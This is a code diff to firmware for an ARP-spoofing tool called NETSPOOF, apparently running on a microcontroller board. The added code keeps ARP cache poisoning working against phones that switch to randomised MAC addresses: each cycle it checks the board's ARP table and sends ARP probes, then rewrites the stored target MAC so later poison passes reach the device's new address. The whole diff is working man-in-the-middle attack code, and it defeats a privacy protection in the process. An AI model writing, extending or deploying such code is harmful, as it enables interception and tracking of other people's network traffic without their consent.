@@ -3758,6 +3758,7 @@ static void _handleOtherTcp(NetSpoofSlot *slot) {
 static void _svcLoop(void *arg) {
     (void)arg;
     uint32_t lastPoison = 0;
+    int macProbeIdx = 0;
 
     while (s_svcRun) {
         NetSpoofSlot *slot = _slotTake();
@@ -3788,6 +3789,42 @@ static void _svcLoop(void *arg) {
             for (int i = 0; i < livePairs; i++) {
                 NetSpoofPair p;
                 if (_pairCopy(i, &p)) _poisonPair(p, 1);
+            }
+            // A phone that enables a randomised MAC changes its L2 address
+            // after joining while keeping its IPv4 address, so a pair pinned to
+            // the old MAC silently stops reaching it. Probe one pair per cycle
+            // (round-robin, cheap) and adopt a changed target MAC when the
+            // board's own neighbour table learns it; the next poison pass then
+            // covers the new address instead of the stale one.
+            if (livePairs > 0) {
+                NetSpoofPair p;
+                int idx = macProbeIdx++ % livePairs;
+                if (_pairCopy(idx, &p)) {
+                    uint8_t fresh[6] = {0};
+                    bool changed = _arpTableLookup(p.target, fresh) &&
+                                   !_sameMac(fresh, p.targetMac) && !_sameMac(fresh, s_myMac) &&
+                                   !_sameMac(fresh, p.gatewayMac);
+                    if (changed) {
+                        _lock();
+                        if (idx < s_pairCount && s_pairs()[idx].target == p.target) {
+                            memcpy(s_pairs()[idx].targetMac, fresh, 6);
+                        }
+                        _unlock();
+                        Serial.printf(
+                            "[NETSPOOF] target %s moved to %s (randomised MAC)\n",
+                            p.target.toString().c_str(),
+                            _macStr(fresh).c_str()
+                        );
+                    } else {
+                        struct netif *iface = _staNetif();
+                        if (iface) {
+                            ip4_addr_t ti = {_ip32(p.target)};
+                            LOCK_TCPIP_CORE();
+                            etharp_request(iface, &ti);
+                            UNLOCK_TCPIP_CORE();
+                        }
+                    }
+                }
             }
         }
 
